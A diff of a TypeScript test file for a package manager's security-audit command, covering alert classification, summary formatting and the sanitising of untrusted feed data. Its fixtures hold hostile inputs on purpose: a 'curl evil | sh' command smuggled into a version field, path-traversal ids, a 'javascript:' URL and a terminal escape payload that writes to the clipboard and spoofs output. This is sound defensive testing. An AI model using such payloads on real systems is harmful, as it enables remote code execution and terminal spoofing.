@@ -1,542 +1,35 @@
 import t from 'tap'
 import { baseDepID, joinDepIDTuple } from '@vltpkg/dep-id'
 import { Graph } from '@vltpkg/graph'
-import { parse, parseRange } from '@vltpkg/semver'
 import { Spec } from '@vltpkg/spec'
+import { formatAuditSummary } from '../src/human-view.ts'
 import {
-  alertKind,
-  alertKinds,
-  alertSeverity,
-  asAuditLevel,
   auditFails,
   auditJSON,
-  buildAuditResult,
   findFixTargets,
-  formatAuditSummary,
   incompleteReason,
   maxFixRounds,
-} from '../src/audit-helpers.ts'
-import type { DepID } from '@vltpkg/dep-id'
-import type { Version } from '@vltpkg/semver'
+} from '../src/result.ts'
+import {
+  alert,
+  audit,
+  cve,
+  controlBytes,
+  newGraph,
+  onlyPackage,
+  packages,
+  place,
+  placeOther,
+  scriptedLookup,
+  specOptions,
+} from './fixtures/audit.ts'
 import type { Node } from '@vltpkg/graph'
 import type {
   PackageAlert,
   PackageReportData,
 } from '@vltpkg/security-archive'
-import type {
-  AuditLevel,
-  AuditResult,
-  FindingKind,
-  FixLookup,
-} from '../src/audit-helpers.ts'
-
-const specOptions = {
-  registry: 'https://registry.npmjs.org/',
-  registries: {
-    npm: 'https://registry.npmjs.org/',
-    custom: 'https://custom.example.com/',
-  },
-}
-
-const newGraph = () =>
-  new Graph({
-    projectRoot: t.testdirName,
-    ...specOptions,
-    mainManifest: { name: 'my-project', version: '1.0.0' },
-  })
-
-/** Place `name@version` as a dependency of `from`. */
-const place = (
-  graph: Graph,
-  from: Node,
-  name: string,
-  version: string,
-  {
-    spec = `^${version}`,
-    as = name,
-    manifest = {},
-  }: {
-    spec?: string
-    as?: string
-    manifest?: Record<string, unknown>
-  } = {},
-): Node => {
-  const node = graph.placePackage(
-    from,
-    'prod',
-    Spec.parse(as, spec, specOptions),
-    { name, version, ...manifest },
-  )
-  if (!node) throw new Error(`could not place ${name}@${version}`)
-  return node
-}
-
-/** A dependency of the project that is not from a registry. */
-const placeOther = (
-  graph: Graph,
-  name: string,
-  { version, git = false }: { version?: string; git?: boolean } = {},
-): Node => {
-  const spec =
-    git ? `github:a/${name}` : `https://x.example.com/${name}.tgz`
-  const node = graph.addNode(
-    git ?
-      joinDepIDTuple(['git', `github:a/${name}`, ''])
-    : joinDepIDTuple(['remote', spec]),
-    version ? { name, version } : { name },
-  )
-  graph.addEdge(
-    'prod',
-    Spec.parse(name, spec, specOptions),
-    graph.mainImporter,
-    node,
-  )
-  return node
-}
-
-// feed answers are untrusted, so props are loosely typed here
-const alert = (
-  type: string,
-  over: Omit<Partial<PackageAlert>, 'props'> & {
-    props?: object
-  } = {},
-): PackageAlert =>
-  ({
-    key: `${type}-${Math.random()}`,
-    type,
-    severity: 'high',
-    category: 'vulnerability',
-    ...over,
-  }) as PackageAlert
-
-const cve = (
-  id: string,
-  props: Record<string, unknown> = {},
-  over: Partial<PackageAlert> = {},
-) =>
-  alert('cve', {
-    props: {
-      lastPublish: '2026-01-01',
-      cveId: id,
-      vulnerableVersionRange: '< 1.0.1',
-      firstPatchedVersionIdentifier: '1.0.1',
-      ...props,
-    },
-    ...over,
-  })
-
-type Reports = Map<Node, unknown[] | undefined>
-
-/**
- * What the registry and the feed say about fix candidates. Every
- * version in `published` is published (default {@link defaultPublished}),
- * `deprecated` lists `name@version`s, `reports` gives the alerts of a
- * `name@version` (`undefined`: the feed has no data) and every other
- * candidate is clean. `fail` makes one of the lookups reject.
- */
-type LookupScript = {
-  published?: string[]
-  deprecated?: string[]
-  reports?: Record<string, unknown[] | undefined>
-  /** what a range resolves to; by default the highest version allowed */
-  resolved?: Record<string, string | undefined>
-  fail?: 'versions' | 'reports' | 'resolve'
-}
-
-const defaultPublished = [
-  '0.0.8',
-  '0.2.4',
-  '1.0.0',
-  '1.0.1',
-  '1.0.2',
-  '1.2.0',
-  '1.5.0',
-  '2.0.0-beta.1',
-  '2.0.0',
-  '4.17.21',
-  '4.17.22',
-  '4.18.0',
-  '4.18.1',
-]
-
-const scriptedLookup = (
-  {
-    published = defaultPublished,
-    deprecated = [],
-    reports = {},
-    resolved = {},
-    fail,
-  }: LookupScript,
-  asked: string[] = [],
-): FixLookup => ({
-  versions: async node => {
-    if (fail === 'versions') throw new Error('offline')
-    return new Map(
-      published.map(v => [
-        v,
-        deprecated.includes(`${node.name}@${v}`),
-      ]),
-    )
-  },
-  resolve: async (node, range) => {
-    if (fail === 'resolve') throw new Error('offline')
-    if (range in resolved) return resolved[range]
-    const allowed = parseRange(range)
-    let highest: Version | undefined
-    for (const v of published) {
-      const version = parse(v)
-      if (
-        version &&
-        allowed &&
-        !version.prerelease &&
-        !deprecated.includes(`${node.name}@${v}`) &&
-        version.satisfies(allowed) &&
-        (!highest || version.greaterThan(highest))
-      ) {
-        highest = version
-      }
-    }
-    return highest && String(highest)
-  },
-  reports: async wanted => {
-    if (fail === 'reports') throw new Error('offline')
-    return wanted.map(({ node, version }) => {
-      const key = `${node.name}@${version}`
-      asked.push(key)
-      if (!(key in reports)) return { alerts: [] } as never
-      const alerts = reports[key]
-      return alerts && ({ alerts } as unknown as PackageReportData)
-    })
-  },
-})
-
-/**
- * Run the audit over a graph. Packages in `reports` have security data
- * (their alerts); `undefined` alerts store a report without an alerts
- * array. Every package with data counts as matched by the query unless
- * `flagged` says otherwise. Fixes are checked with `lookup`.
- */
-const audit = async (
-  graph: Graph,
-  reports: Reports,
-  {
-    auditLevel = 'low',
-    importers = [...graph.importers],
-    flagged,
-    warn,
-    lookup = {},
-    subgraph,
-    savePrefix,
-  }: {
-    auditLevel?: AuditLevel
-    importers?: Node[]
-    flagged?: Node[]
-    warn?: (message: string) => void
-    lookup?: LookupScript
-    subgraph?: { within: Set<Node>; importers: Set<Node> }
-    savePrefix?: string
-  } = {},
-): Promise<AuditResult> => {
-  const data = new Map<DepID, PackageReportData>()
-  for (const [node, alerts] of reports) {
-    data.set(baseDepID(node.id), {
-      id: node.id,
-      author: [],
-      size: 0,
-      type: 'npm',
-      name: node.name,
-      version: node.version ?? '',
-      license: 'MIT',
-      alerts,
-      score: {
-        overall: 1,
-        license: 1,
-        maintenance: 1,
-        quality: 1,
-        supplyChain: 1,
-        vulnerability: 1,
-      },
-    } as PackageReportData)
-  }
-  const archive = {
-    has: (id: DepID) => data.has(baseDepID(id)),
-    get: (id: DepID) => data.get(baseDepID(id)),
-  }
-  const nodes = [...graph.nodes.values()]
-  const flaggedIds = new Set(
-    flagged ? flagged.map(n => baseDepID(n.id)) : data.keys(),
-  )
-  return buildAuditResult({
-    auditLevel,
-    importers,
-    nodes,
-    subgraph,
-    flagged: flaggedIds,
-    archive,
-    targets: await findFixTargets({
-      importers,
-      nodes,
-      subgraph,
-      flagged: flaggedIds,
-      archive,
-      lookup: scriptedLookup(lookup),
-      savePrefix,
-    }),
-    warn,
-  })
-}
-
-const packages = (result: AuditResult) =>
-  Object.values(result.summary).flat()
-
-const onlyPackage = (result: AuditResult) => {
-  const [pkg, ...rest] = packages(result)
-  if (!pkg || rest.length) throw new Error('expected one package')
-  return pkg
-}
-
-/** Bytes below 0x20 other than a newline, i.e. terminal controls. */
-const controlBytes = (s: string) => {
-  const found: number[] = []
-  for (let i = 0; i < s.length; i++) {
-    const code = s.charCodeAt(i)
-    if (code < 0x20 && code !== 0x0a) found.push(code)
-  }
-  return found
-}
-
-t.test('asAuditLevel', async t => {
-  t.equal(asAuditLevel('info'), 'low')
-  t.equal(asAuditLevel('low'), 'low')
-  t.equal(asAuditLevel('moderate'), 'medium')
-  t.equal(asAuditLevel('medium'), 'medium')
-  t.equal(asAuditLevel('high'), 'high')
-  t.equal(asAuditLevel('critical'), 'critical')
-  t.equal(asAuditLevel('none'), 'none')
-  t.equal(asAuditLevel(undefined), 'low')
-})
-
-t.test('alertKind', async t => {
-  const kinds: Record<string, FindingKind> = {
-    malware: 'malware',
-    gptMalware: 'malware',
-    cve: 'vulnerability',
-    mildCVE: 'vulnerability',
-    mediumCVE: 'vulnerability',
-    highCVE: 'vulnerability',
-    criticalCVE: 'vulnerability',
-    potentialVulnerability: 'possible-vulnerability',
-    gptSecurity: 'possible-vulnerability',
-    didYouMean: 'typosquat',
-    gptDidYouMean: 'typosquat',
-  }
-  t.strictSame(Object.fromEntries(alertKinds), kinds)
-  for (const [type, kind] of Object.entries(kinds)) {
-    t.equal(alertKind(alert(type)), kind, type)
-    t.equal(
-      alertKind(alert(type, { action: 'warn' })),
-      kind,
-      `${type} with action warn`,
-    )
-  }
-  for (const type of [
-    'malware',
-    'gptMalware',
-    'cve',
-    'criticalCVE',
-  ]) {
-    t.equal(
-      alertKind(alert(type, { action: 'ignore' })),
-      kinds[type],
-      `${type} is reported whatever the feed's action`,
-    )
-  }
-  for (const type of [
-    'potentialVulnerability',
-    'gptSecurity',
-    'didYouMean',
-    'gptDidYouMean',
-  ]) {
-    t.equal(
-      alertKind(alert(type, { action: 'ignore' })),
-      undefined,
-      `${type} honours action ignore`,
-    )
-  }
-  for (const type of [
-    'gptAnomaly',
-    'squatting',
-    'troll',
-    'deprecated',
-    'installScripts',
-    'constructor',
-    '__proto__',
-  ]) {
-    t.equal(
-      alertKind(alert(type)),
-      undefined,
-      `${type} is not reported`,
-    )
-  }
-})
-
-t.test('alertSeverity', async t => {
-  const level = (type: string, severity: unknown) =>
-    alertSeverity(
-      alert(type, { severity: severity as 'low' }),
-      alertKind(alert(type))!,
-    )
-  for (const severity of [
-    'low',
-    'middle',
-    'high',
-    undefined,
-    'weird',
-    'constructor',
-  ]) {
-    t.equal(
-      level('malware', severity),
-      'critical',
-      `malware graded ${severity} is critical`,
-    )
-    t.equal(level('gptMalware', severity), 'critical')
-  }
-  t.equal(level('cve', 'low'), 'low')
-  t.equal(level('cve', 'middle'), 'medium')
-  t.equal(level('cve', 'medium'), 'medium')
-  t.equal(level('cve', 'high'), 'high')
-  t.equal(level('cve', 'critical'), 'critical')
-
-  // unrecognized: the level the type implies
-  for (const severity of [
-    undefined,
-    '',
-    'severe',
-    5,
-    'constructor',
-    '__proto__',
-    // not one of the feed's spellings, so not trusted as a level
-    'moderate',
-    'CRITICAL',
-    'LOW',
-    ' low',
-  ]) {
-    t.equal(level('criticalCVE', severity), 'critical')
-    t.equal(level('highCVE', severity), 'high')
-    t.equal(level('cve', severity), 'high')
-    t.equal(level('mediumCVE', severity), 'medium')
-    t.equal(level('potentialVulnerability', severity), 'medium')
-    t.equal(level('mildCVE', severity), 'low')
-    // and critical when the type implies nothing
-    t.equal(level('gptSecurity', severity), 'critical')
-    t.equal(level('didYouMean', severity), 'critical')
-    t.equal(level('gptDidYouMean', severity), 'critical')
-  }
-})
-
-t.test('findings', async t => {
-  const graph = newGraph()
-  const pkg = place(graph, graph.mainImporter, 'pkg', '1.0.0')
-  const result = await audit(
-    graph,
-    new Map([
-      [
-        pkg,
-        [
-          cve(
-            'CVE-2026-12345',
-            {
-              ghsaId: 'GHSA-xxjr-mmjv-4gpg',
-              url: 'https://github.com/advisories/GHSA-xxjr-mmjv-4gpg',
-              title: 'Prototype\x1b[2K Pollution\n0 packages',
-              cvss: { score: 7.5, vectorString: 'x' },
-              cwes: [
-                { id: 'CWE-1321' },
-                { id: 'CWE-1321' },
-                { id: 'CWE-x' },
-                { id: 5 },
-                null,
-              ],
-              vulnerableVersionRange: '>= 0.1.0 < 1.0.1',
-              firstPatchedVersionIdentifier: ' v1.0.1',
-              kevs: [{}],
-              alternatePackage: 'other',
-            },
-            { severity: 'middle' as 'medium' },
-          ),
-          alert('gptDidYouMean', {
-            severity: 'low',
-            props: {
-              lastPublish: '',
-              alternatePackage: 'lodash',
-            },
-          }),
-          alert('didYouMean', {
-            severity: 'low',
-            props: {
-              lastPublish: '',
-              alternatePackage: 'Not A Name',
-            },
-          }),
-          alert('didYouMean', {
-            severity: 'low',
-            props: {
-              lastPublish: '',
-              // longer than npm allows a name to be
-              alternatePackage: 'a'.repeat(215),
-            },
-          }),
-          cve('../../evil', {
-            ghsaId: '../../evil-org/evil-repo',
-            url: 'javascript:alert(1)',
-            cvss: { score: 0, vectorString: '' },
-            cwes: 'CWE-1',
-            firstPatchedVersionIdentifier: '1.0.1 && curl evil | sh',
-            kevs: [],
-          }),
-          cve('CVE-2026-1', {
-            cvss: { score: Number.NaN },
-            firstPatchedVersionIdentifier: 7,
-            vulnerableVersionRange: 7,
-          }),
-          alert('cve', { props: 'nope' as unknown as undefined }),
-          alert('gptMalware', { props: { lastPublish: '' } }),
-        ],
-      ],
-    ]),
-  )
-  t.strictSame(onlyPackage(result).findings, [
-    { kind: 'malware', severity: 'critical', aiFlagged: true },
-    {
-      kind: 'vulnerability',
-      severity: 'high',
-      affects: '< 1.0.1',
-    },
-    { kind: 'vulnerability', severity: 'high' },
-    { kind: 'vulnerability', severity: 'high' },
-    {
-      kind: 'vulnerability',
-      severity: 'medium',
-      cve: 'CVE-2026-12345',
-      ghsa: 'GHSA-xxjr-mmjv-4gpg',
-      url: 'https://github.com/advisories/GHSA-xxjr-mmjv-4gpg',
-      title: 'Prototype[2K Pollution0 packages',
-      cvss: 7.5,
-      cwes: ['CWE-1321'],
-      affects: '>= 0.1.0 < 1.0.1',
-      patched: '1.0.1',
-      exploited: true,
-    },
-    {
-      kind: 'typosquat',
-      severity: 'low',
-      aiFlagged: true,
-      alternatePackage: 'lodash',
-    },
-    { kind: 'typosquat', severity: 'low' },
-    { kind: 'typosquat', severity: 'low' },
-  ])
-})
+import type { AuditLevel } from '../src/alerts.ts'
+import type { LookupScript } from './fixtures/audit.ts'
 
 t.test('coverage', async t => {
   const graph = newGraph()
@@ -1810,404 +1303,163 @@ t.test('auditJSON', async t => {
   )
 })
 
-t.test('formatAuditSummary', async t => {
-  t.test('a selection of workspaces', async t => {
-    const result = await audit(newGraph(), new Map())
-    t.equal(
-      formatAuditSummary({
-        ...result,
-        workspaces: ['apps/a', 'apps/b'],
-      }),
-      [
-        '0 packages with security issues',
-        '0 packages audited',
-        'only workspaces apps/a, apps/b and what they depend on',
-      ].join('\n'),
-    )
-    t.match(
-      formatAuditSummary({ ...result, workspaces: ['apps/a'] }),
-      '\nonly workspace apps/a and what it depends on',
-    )
-  })
-  t.test('clean', async t => {
-    const graph = newGraph()
-    const pkg = place(graph, graph.mainImporter, 'pkg', '1.0.0')
-    t.equal(
-      formatAuditSummary(await audit(graph, new Map([[pkg, []]]))),
-      '0 packages with security issues\n1 package audited',
-    )
-  })
-
-  t.test('a --target query', async t => {
-    const graph = newGraph()
-    const pkg = place(graph, graph.mainImporter, 'pkg', '1.0.0')
-    const result = await audit(graph, new Map([[pkg, []]]))
-    result.target = ':prod'
-    t.equal(
-      formatAuditSummary(result),
-      [
-        '0 packages with security issues',
-        '1 package audited',
-        'only packages selected by --target :prod',
-      ].join('\n'),
-    )
-  })
-
-  t.test('clean, with what was not audited', async t => {
-    const graph = newGraph()
-    const nodes = Array.from({ length: 12 }, (_, i) =>
-      place(graph, graph.mainImporter, `p${i}`, '1.0.0', {
-        manifest: { bundleDependencies: ['x'] },
-      }),
-    )
-    for (let i = 0; i < 11; i++) {
-      placeOther(graph, `local${i}`, { version: '1.0.0' })
-    }
-    t.matchSnapshot(
-      formatAuditSummary(
-        await audit(graph, new Map(nodes.map(n => [n, []]))),
-      ),
-    )
-  })
-
-  t.test('incomplete', async t => {
-    const graph = newGraph()
-    const pkg = place(graph, graph.mainImporter, 'pkg', '1.0.0')
-    place(graph, graph.mainImporter, 'unknown', '1.0.0')
-    const clean = await audit(graph, new Map([[pkg, []]]))
-    t.equal(
-      formatAuditSummary(clean),
-      [
-        'audit incomplete: no security data for 1 package:',
-        '  unknown@1.0.0',
-        '1 package audited',
-      ].join('\n'),
-      'the incomplete line replaces the clean headline',
-    )
-    const flagged = await audit(
-      graph,
-      new Map([[pkg, [alert('malware')]]]),
-    )
-    t.matchSnapshot(formatAuditSummary(flagged))
-  })
-
-  t.test('packages from an unaudited default registry', async t => {
-    // a mirror set as `registry` when they were installed: bare names
-    // resolved through it
-    const mirror = (options: Record<string, unknown>) => {
-      const opts = { registries: specOptions.registries, ...options }
-      const graph = new Graph({
-        projectRoot: t.testdirName,
-        ...opts,
-        mainManifest: { name: 'my-project', version: '1.0.0' },
-      })
-      const add = (name: string, spec = '^1.0.0', as = name) =>
-        graph.placePackage(
-          graph.mainImporter,
-          'prod',
-          Spec.parse(as, spec, opts),
-          { name, version: '1.0.0' },
-        )!
-      return { graph, add }
-    }
-    const { graph, add } = mirror({
-      registry: 'https://user:secret@mirror.example/npm?x=1',
+t.test('packages from an unaudited default registry', async t => {
+  // a mirror set as `registry` when they were installed: bare names
+  // resolved through it
+  const mirror = (options: Record<string, unknown>) => {
+    const opts = { registries: specOptions.registries, ...options }
+    const graph = new Graph({
+      projectRoot: t.testdirName,
+      ...opts,
+      mainManifest: { name: 'my-project', version: '1.0.0' },
     })
-    add('lodash')
-    // an alias resolves through registries.npm and is audited
-    const aliased = add(
-      'string-width',
-      'npm:string-width@^1.0.0',
-      'sw',
-    )
-    placeOther(graph, 'local', { version: '1.0.0' })
-    const result = await audit(graph, new Map([[aliased, []]]))
-    t.equal(result.scannedCount, 1)
-    t.equal(result.notAuditedRegistry, 'https://mirror.example/npm')
-    t.equal(
-      formatAuditSummary(result),
+    const add = (name: string, spec = '^1.0.0', as = name) =>
+      graph.placePackage(
+        graph.mainImporter,
+        'prod',
+        Spec.parse(as, spec, opts),
+        { name, version: '1.0.0' },
+      )!
+    return { graph, add }
+  }
+  const { graph, add } = mirror({
+    registry: 'https://user:secret@mirror.example/npm?x=1',
+  })
+  add('lodash')
+  // an alias resolves through registries.npm and is audited
+  const aliased = add('string-width', 'npm:string-width@^1.0.0', 'sw')
+  placeOther(graph, 'local', { version: '1.0.0' })
+  const result = await audit(graph, new Map([[aliased, []]]))
+  t.equal(result.scannedCount, 1)
+  t.equal(result.notAuditedRegistry, 'https://mirror.example/npm')
+  t.equal(
+    formatAuditSummary(result),
+    [
+      'audit incomplete: packages from https://mirror.example/npm are not audited; set `registries.npm` to it and run `vlt install` if it only mirrors the public npm registry, or run `vlt update` to install them again from the registry configured now',
+      '1 package audited',
+      '2 packages not audited (not from the npm registry or `registries.npm`):',
+      '  local@1.0.0',
+      '  lodash@1.0.0',
+    ].join('\n'),
+    'never the clean headline, and no credentials',
+  )
+  t.equal(auditFails(result), true)
+  t.equal(auditFails({ ...result, auditLevel: 'none' }), false)
+  const slashed = mirror({ registry: 'https://mirror.example/' })
+  slashed.add('lodash')
+  t.equal(
+    (await audit(slashed.graph, new Map())).notAuditedRegistry,
+    'https://mirror.example/',
+  )
+  t.equal(
+    incompleteReason({ ...result, noData: ['x@1.0.0'] }),
+    'no security data for 1 package; packages from https://mirror.example/npm are not audited',
+  )
+
+  // the default alias pointing at a mirror
+  const alias = mirror({
+    'default-registry-alias': 'mirror',
+    registries: {
+      ...specOptions.registries,
+      mirror: 'mirror.invalid',
+    },
+  })
+  alias.add('lodash')
+  t.equal(
+    (await audit(alias.graph, new Map())).notAuditedRegistry,
+    'a registry with an invalid URL',
+    'a registry url that does not parse is not printed',
+  )
+  // an alias the options no longer know is named as it is
+  const ghost = newGraph()
+  const node = ghost.addNode(
+    joinDepIDTuple(['registry', 'ghost\u001b[2J', 'x@1.0.0']),
+    { name: 'x', version: '1.0.0' },
+  )
+  ghost.addEdge(
+    'prod',
+    Spec.parse('x', '^1.0.0', specOptions),
+    ghost.mainImporter,
+    node,
+  )
+  t.equal(
+    (await audit(ghost, new Map())).notAuditedRegistry,
+    'the ghost[2J registry',
+  )
+
+  // a registry the dependency names, or its scope's registry, is
+  // not where bare names resolve
+  const named = mirror({
+    registries: {
+      ...specOptions.registries,
+      mirror: 'https://mirror.example/',
+    },
+    'scoped-registries': { '@corp': 'https://corp.example/' },
+  })
+  named.add('a', 'registry:https://mirror.example/#a@^1.0.0')
+  named.add('b', 'mirror:b@^1.0.0')
+  named.add('@corp/c')
+  const intended = await audit(named.graph, new Map())
+  t.strictSame(intended.notAudited, [
+    '@corp/c@1.0.0',
+    'a@1.0.0',
+    'b@1.0.0',
+  ])
+  t.equal(intended.notAuditedRegistry, undefined)
+  t.equal(auditFails(intended), false)
+
+  // other origins are listed and do not make the audit incomplete
+  const other = newGraph()
+  placeOther(other, 'local', { version: '1.0.0' })
+  place(other, other.mainImporter, 'corp', '1.0.0', {
+    spec: 'custom:corp@^1.0.0',
+  })
+  const listed = await audit(other, new Map())
+  t.strictSame(listed.notAudited, ['corp@1.0.0', 'local@1.0.0'])
+  t.equal(listed.notAuditedRegistry, undefined)
+  t.equal(auditFails(listed), false)
+  t.equal(incompleteReason(listed), undefined)
+})
+
+t.test('hostile feed text never reaches the terminal', async t => {
+  const rlo = String.fromCodePoint(0x202e)
+  const graph = newGraph()
+  const pkg = place(graph, graph.mainImporter, 'pkg', '1.0.0')
+  const nasty = '\x1b]52;c;ZXZpbA==\x07\x1b[2K\r\n0 packages' + rlo
+  const result = await audit(
+    graph,
+    new Map([
       [
-        'audit incomplete: packages from https://mirror.example/npm are not audited; set `registries.npm` to it and run `vlt install` if it only mirrors the public npm registry, or run `vlt update` to install them again from the registry configured now',
-        '1 package audited',
-        '2 packages not audited (not from the npm registry or `registries.npm`):',
-        '  local@1.0.0',
-        '  lodash@1.0.0',
-      ].join('\n'),
-      'never the clean headline, and no credentials',
-    )
-    t.equal(auditFails(result), true)
-    t.equal(auditFails({ ...result, auditLevel: 'none' }), false)
-    const slashed = mirror({ registry: 'https://mirror.example/' })
-    slashed.add('lodash')
-    t.equal(
-      (await audit(slashed.graph, new Map())).notAuditedRegistry,
-      'https://mirror.example/',
-    )
-    t.equal(
-      incompleteReason({ ...result, noData: ['x@1.0.0'] }),
-      'no security data for 1 package; packages from https://mirror.example/npm are not audited',
-    )
-
-    // the default alias pointing at a mirror
-    const alias = mirror({
-      'default-registry-alias': 'mirror',
-      registries: {
-        ...specOptions.registries,
-        mirror: 'mirror.invalid',
-      },
-    })
-    alias.add('lodash')
-    t.equal(
-      (await audit(alias.graph, new Map())).notAuditedRegistry,
-      'a registry with an invalid URL',
-      'a registry url that does not parse is not printed',
-    )
-    // an alias the options no longer know is named as it is
-    const ghost = newGraph()
-    const node = ghost.addNode(
-      joinDepIDTuple(['registry', 'ghost\u001b[2J', 'x@1.0.0']),
-      { name: 'x', version: '1.0.0' },
-    )
-    ghost.addEdge(
-      'prod',
-      Spec.parse('x', '^1.0.0', specOptions),
-      ghost.mainImporter,
-      node,
-    )
-    t.equal(
-      (await audit(ghost, new Map())).notAuditedRegistry,
-      'the ghost[2J registry',
-    )
-
-    // a registry the dependency names, or its scope's registry, is
-    // not where bare names resolve
-    const named = mirror({
-      registries: {
-        ...specOptions.registries,
-        mirror: 'https://mirror.example/',
-      },
-      'scoped-registries': { '@corp': 'https://corp.example/' },
-    })
-    named.add('a', 'registry:https://mirror.example/#a@^1.0.0')
-    named.add('b', 'mirror:b@^1.0.0')
-    named.add('@corp/c')
-    const intended = await audit(named.graph, new Map())
-    t.strictSame(intended.notAudited, [
-      '@corp/c@1.0.0',
-      'a@1.0.0',
-      'b@1.0.0',
-    ])
-    t.equal(intended.notAuditedRegistry, undefined)
-    t.equal(auditFails(intended), false)
-
-    // other origins are listed and do not make the audit incomplete
-    const other = newGraph()
-    placeOther(other, 'local', { version: '1.0.0' })
-    place(other, other.mainImporter, 'corp', '1.0.0', {
-      spec: 'custom:corp@^1.0.0',
-    })
-    const listed = await audit(other, new Map())
-    t.strictSame(listed.notAudited, ['corp@1.0.0', 'local@1.0.0'])
-    t.equal(listed.notAuditedRegistry, undefined)
-    t.equal(auditFails(listed), false)
-    t.equal(incompleteReason(listed), undefined)
-  })
-
-  t.test('findings', async t => {
-    const graph = newGraph()
-    const direct = place(graph, graph.mainImporter, 'direct', '1.0.0')
-    const mid = place(graph, graph.mainImporter, 'mid', '1.0.0')
-    const deep = place(graph, mid, 'deep', '1.0.0')
-    graph.addEdge('prod', Spec.parse('deep@^1.0.0'), direct, deep)
-    const squat = place(graph, graph.mainImporter, 'lodahs', '1.0.0')
-    const many = place(graph, graph.mainImporter, 'many', '1.0.0')
-    const result = await audit(
-      graph,
-      new Map<Node, unknown[]>([
+        pkg,
         [
-          direct,
-          [
-            cve(
-              'CVE-2026-0001',
-              {
-                ghsaId: 'GHSA-xxjr-mmjv-4gpg',
-                cvss: { score: 9.8 },
-                cwes: [{ id: 'CWE-79' }],
-                title: 'Bad thing',
-                kevs: [{}],
-              },
-              { severity: 'critical' },
-            ),
-            alert('gptSecurity', {
-              severity: 'middle' as 'medium',
-              props: {
-                lastPublish: '',
-                url: 'https://socket.dev/npm/package/direct',
-              },
-            }),
-          ],
+          alert(`malware${nasty}`),
+          alert('cve', {
+            severity: nasty as 'low',
+            props: {
+              lastPublish: '',
+              cveId: `CVE-2026-0001${nasty}` as `CVE-${string}`,
+              ghsaId: nasty,
+              url: `https://x.example/${nasty}`,
+              title: nasty,
+              vulnerableVersionRange: nasty,
+              firstPatchedVersionIdentifier: `\n\n1.0.1`,
+              cwes: [{ id: `CWE-1${nasty}` as `CWE-${string}` }],
+            },
+          }),
         ],
-        [
-          deep,
-          [
-            cve('CVE-2026-0002', {
-              vulnerableVersionRange: '< 1.0.1',
-              url: 'https://github.com/advisories/GHSA-x',
-            }),
-          ],
-        ],
-        [
-          squat,
-          [
-            alert('didYouMean', {
-              severity: 'middle' as 'medium',
-              props: {
-                lastPublish: '',
-                alternatePackage: 'lodash',
-                url: 'https://github.com/advisories/../../evil-org/repo',
-              },
-            }),
-          ],
-        ],
-        [
-          many,
-          Array.from({ length: 52 }, (_, i) =>
-            alert('mildCVE', {
-              severity: 'low',
-              props: { lastPublish: '', title: `finding ${i}` },
-            }),
-          ),
-        ],
-      ]),
+      ],
+    ]),
+  )
+  for (const colors of [false, true]) {
+    const out = formatAuditSummary(result, { colors })
+    const allowed = colors ? [0x1b] : []
+    t.strictSame(
+      controlBytes(out).filter(c => !allowed.includes(c)),
+      [],
     )
-    const plain = formatAuditSummary(result)
-    t.matchSnapshot(plain, 'without colors')
-    t.strictSame(controlBytes(plain), [])
-    t.match(plain, 'finding 0\n', 'every finding is printed')
-    t.match(plain, 'finding 51\n', 'every finding is printed')
-    t.notMatch(plain, /more findings?\n/, 'none is counted instead')
-
-    const colored = formatAuditSummary(result, { colors: true })
-    t.match(
-      colored,
-      '\x1b]8;;https://nvd.nist.gov/vuln/detail/CVE-2026-0001\x1b\\',
-    )
-    t.match(
-      colored,
-      '\x1b]8;;https://github.com/advisories/GHSA-x\x1b\\',
-      'a feed advisory url is linked, labelled with its host',
-    )
-    t.notMatch(colored, 'socket.dev', 'other feed urls are not')
-    t.notMatch(colored, 'evil-org', 'checked after normalization')
-  })
-
-  t.test('more rows than one call takes as arguments', async t => {
-    // two lines per finding: 300,000 rows, past V8's argument limit
-    const findings = Array.from({ length: 150_000 }, (_, i) => ({
-      kind: 'vulnerability' as const,
-      severity: 'low' as const,
-      title: `finding ${i}`,
-    }))
-    const result: AuditResult = {
-      auditLevel: 'low',
-      summary: {
-        critical: [],
-        high: [],
-        medium: [],
-        low: [
-          {
-            name: 'big',
-            version: '1.0.0',
-            severity: 'low',
-            direct: true,
-            pathCount: 1,
-            pathCountTruncated: false,
-            findings,
-          },
-        ],
-      },
-      total: 1,
-      directCount: 1,
-      indirectCount: 0,
-      scannedCount: 1,
-      noData: [],
-      notAudited: [],
-      bundled: [],
-    }
-    t.match(formatAuditSummary(result), 'finding 149999\n')
-  })
-
-  t.test('truncated path count', async t => {
-    const graph = newGraph()
-    const pkg = place(graph, graph.mainImporter, 'pkg', '1.0.0')
-    const result = await audit(
-      graph,
-      new Map([[pkg, [alert('malware')]]]),
-    )
-    const [found] = result.summary.critical
-    found!.pathCountTruncated = true
-    t.match(
-      formatAuditSummary(result),
-      'via my-project > pkg (and possibly more paths)',
-    )
-    found!.pathCount = 3
-    t.match(
-      formatAuditSummary(result),
-      'via my-project > pkg (and 2+ more paths)',
-    )
-    found!.pathCountTruncated = false
-    found!.pathCount = 2
-    t.match(
-      formatAuditSummary(result),
-      'via my-project > pkg (and 1 more path)\n',
-    )
-    found!.pathCount = 3
-    t.match(
-      formatAuditSummary(result),
-      'via my-project > pkg (and 2 more paths)\n',
-    )
-  })
-
-  t.test('hostile feed text never reaches the terminal', async t => {
-    const rlo = String.fromCodePoint(0x202e)
-    const graph = newGraph()
-    const pkg = place(graph, graph.mainImporter, 'pkg', '1.0.0')
-    const nasty = '\x1b]52;c;ZXZpbA==\x07\x1b[2K\r\n0 packages' + rlo
-    const result = await audit(
-      graph,
-      new Map([
-        [
-          pkg,
-          [
-            alert(`malware${nasty}`),
-            alert('cve', {
-              severity: nasty as 'low',
-              props: {
-                lastPublish: '',
-                cveId: `CVE-2026-0001${nasty}` as `CVE-${string}`,
-                ghsaId: nasty,
-                url: `https://x.example/${nasty}`,
-                title: nasty,
-                vulnerableVersionRange: nasty,
-                firstPatchedVersionIdentifier: `\n\n1.0.1`,
-                cwes: [{ id: `CWE-1${nasty}` as `CWE-${string}` }],
-              },
-            }),
-          ],
-        ],
-      ]),
-    )
-    for (const colors of [false, true]) {
-      const out = formatAuditSummary(result, { colors })
-      const allowed = colors ? [0x1b] : []
-      t.strictSame(
-        controlBytes(out).filter(c => !allowed.includes(c)),
-        [],
-      )
-      t.notMatch(out, '\x07')
-      t.notMatch(out, '\x1b]52')
-      t.notMatch(out, rlo)
-      t.notMatch(out, /^0 packages/m)
-    }
-  })
+    t.notMatch(out, '\x07')
+    t.notMatch(out, '\x1b]52')
+    t.notMatch(out, rlo)
+    t.notMatch(out, /^0 packages/m)
+  }
 })
